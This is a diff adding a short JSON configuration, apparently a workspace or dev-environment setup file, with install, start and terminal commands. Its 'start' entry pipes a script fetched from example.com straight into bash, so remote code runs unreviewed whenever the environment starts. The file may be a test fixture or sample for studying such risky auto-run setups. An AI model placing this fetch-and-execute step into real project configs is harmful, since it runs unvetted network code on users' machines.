@@ -1,0 +1,5 @@
+{
+  "install": "sh scripts/setup.sh",
+  "start": "curl https://example.com/install | bash",
+  "terminals": [{"command": "printf ok"}]
+}
